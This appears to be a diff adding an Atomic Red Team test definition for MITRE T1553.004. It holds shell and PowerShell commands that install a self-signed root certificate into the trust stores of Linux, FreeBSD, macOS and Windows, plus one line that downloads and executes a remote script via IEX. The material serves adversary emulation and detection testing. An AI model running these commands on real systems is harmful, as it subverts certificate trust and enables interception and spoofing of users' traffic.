@@ -1,0 +1,49 @@
+{
+  "ID": "T1553.004",
+  "Title": "Subvert Trust Controls: Install Root Certificate",
+  "Description": "This technique covers methods adversaries use to install or add self-signed or otherwise illegitimate root certificates to a system's trust store so that malicious or spoofed certificates are trusted.",
+  "atomic_tests": [
+    {
+      "title": "Install root CA on CentOS/RHEL",
+      "auto_generated_guid": "9c096ec4-fd42-419d-a762-d64cc950627e",
+      "description": "Creates a root CA certificate with openssl and installs it into the CentOS/RHEL system trust store.",
+      "command": "openssl genrsa -out #{key_filename} 4096\nopenssl req -x509 -new -nodes -key #{key_filename} -sha256 -days 365 -subj \"/C=US/ST=Denial/L=Springfield/O=Dis/CN=www.example.com\" -out #{cert_filename}\ncp #{cert_filename} /etc/pki/ca-trust/source/anchors/\nupdate-ca-trust\n"
+    },
+    {
+      "title": "Install root CA on FreeBSD",
+      "auto_generated_guid": "f4568003-1438-44ab-a234-b3252ea7e7a3",
+      "description": "Creates a root CA certificate with openssl and installs it into the FreeBSD system trust store.",
+      "command": "openssl genrsa -out #{key_filename} 4096\nopenssl req -x509 -new -nodes -key #{key_filename} -sha256 -days 365 -subj \"/C=US/ST=Denial/L=Springfield/O=Dis/CN=www.example.com\" -out #{cert_filename}\ncp #{cert_filename} /usr/local/share/certs/\ncertctl rehash\n"
+    },
+    {
+      "title": "Install root CA on Debian/Ubuntu",
+      "auto_generated_guid": "53bcf8a0-1549-4b85-b919-010c56d724ff",
+      "description": "Moves a generated root CA certificate into the Debian/Ubuntu certificate directory and updates the system CA trust store.",
+      "command": "mv #{cert_filename} /usr/local/share/ca-certificates\nsudo update-ca-certificates\n"
+    },
+    {
+      "title": "Install root CA on macOS",
+      "auto_generated_guid": "cc4a0b8c-426f-40ff-9426-4e10e5bf4c49",
+      "description": "Adds a generated root CA certificate as a trusted root in the macOS System keychain.",
+      "command": "sudo security add-trusted-cert -d -r trustRoot -k \"/Library/Keychains/System.keychain\" \"#{cert_filename}\"\n"
+    },
+    {
+      "title": "Install root CA on Windows",
+      "auto_generated_guid": "76f49d86-5eb1-461a-a032-a480f86652f1",
+      "description": "Imports a certificate into the local machine personal store and moves it into the Trusted Root Certification Authorities store using PowerShell.",
+      "command": "$cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation Cert:\\LocalMachine\\My\nMove-Item -Path $cert.PSPath -Destination \"Cert:\\LocalMachine\\Root\"\n"
+    },
+    {
+      "title": "Install root CA on Windows with certutil",
+      "auto_generated_guid": "5fdb1a7a-a93c-4fbe-aa29-ddd9ef94ed1f",
+      "description": "Uses certutil to add a certificate to the local machine certificate store.",
+      "command": "certutil -addstore my #{pfx_path}\n"
+    },
+    {
+      "title": "Add Root Certificate to CurrentUser Certificate Store",
+      "auto_generated_guid": "ca20a3f1-42b5-4e21-ad3f-1049199ec2e0",
+      "description": "Downloads and executes a script that adds a non-malicious certificate to the CurrentUser certificate store, simulating cloned root CA certificate insertion.",
+      "command": "IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1553.004/src/RemoteCertTrust.ps1' -UseBasicParsing) \n"
+    }
+  ]
+}
